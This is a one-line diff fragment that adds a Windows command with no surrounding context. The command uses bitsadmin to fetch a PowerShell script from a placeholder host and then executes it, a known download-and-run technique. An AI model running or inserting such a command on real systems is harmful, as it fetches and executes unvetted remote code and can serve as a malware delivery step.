@@ -1,0 +1,1 @@
+`bitsadmin /transfer myJob /download /priority high http://example.com/myScript.ps1 c:\temp\myScript.ps1 powershell.exe -File c:\temp\myScript.ps1`
